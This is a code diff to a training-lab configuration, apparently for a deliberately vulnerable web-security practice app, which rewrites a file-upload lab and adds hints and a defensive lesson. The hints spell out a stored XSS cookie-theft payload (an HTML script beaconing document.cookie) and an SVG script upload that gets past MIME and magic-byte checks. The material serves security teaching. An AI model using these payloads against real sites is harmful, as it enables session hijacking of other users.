@@ -274,14 +274,22 @@ export const LABS = [
     id: 13,
     module: 'upload',
     title: 'Content-Type Bypass',
-    description: 'Bypass file type restrictions',
+    description: 'Sneak active content past an image upload filter, steal the moderator cookie',
     difficulty: 'medium',
     points: 20,
     security: {
-      low: { label: 'No check', protections: [] },
-      medium: { label: 'MIME check', protections: ['mime_check'] },
-      high: { label: 'Full file analysis', protections: ['deep_analysis'] },
+      low: { label: 'No type check', protections: [] },
+      medium: { label: 'MIME check (trusts the Content-Type header)', protections: ['mime_check'] },
+      high: { label: 'Full file analysis (magic bytes)', protections: ['deep_analysis'] },
+      impossible: { label: 'Raster allowlist + inert serving', protections: ['allowlist', 'inert_serving'] },
     },
+    hints: [
+      'Pixelvault is an image host. Sign in with demo / demo123, upload an image, and use "Report to moderator" — a moderator opens your image at /u/<id> in a real browser. Its uploads are served as active content on the SAME origin, and the moderator holds a session cookie (the flag). If you can upload something that runs as script (HTML or SVG) instead of a picture, it runs in the moderator browser and you can steal document.cookie. Watch the Moderation monitor for what beacons back.',
+      'On low there is no type check: upload an .html file with <script>new Image().src="/collect?c="+encodeURIComponent(document.cookie)</script> and report it. On medium the app only accepts image/* — but it trusts the Content-Type you send. SVG is image/svg+xml (passes) AND runs script: upload an <svg><script>…</script></svg> claiming image/svg+xml. Use the "Craft a raw upload" panel to set the Content-Type yourself.',
+      'On high the server ignores your claimed type and analyses the real bytes (magic numbers) + serves with nosniff, so forging the header fails — but a genuinely valid SVG is still a recognized image AND still executes, so the same SVG payload works. Impossible allows only raster images (PNG/JPEG/GIF verified by magic bytes), rejects SVG/HTML, and serves every upload as an attachment (application/octet-stream + nosniff) with the moderator cookie HttpOnly — nothing renders and the cookie is unreadable.',
+    ],
+    impossible:
+      'Only raster images (PNG/JPEG/GIF) are accepted, verified by magic bytes — SVG and HTML are rejected. Every upload is served defensively: Content-Disposition: attachment + application/octet-stream + X-Content-Type-Options: nosniff + a sandbox CSP, so the browser never renders it as active content; and the moderator session cookie is HttpOnly, so even a hypothetical script could not read it. Lesson: an SVG is a valid image AND active content, so allow-listing "images" or even verifying the real type is not enough — allow only inert raster types and serve user uploads as downloads, from an isolated origin, with HttpOnly session cookies.',
   },
 
   // Path Traversal
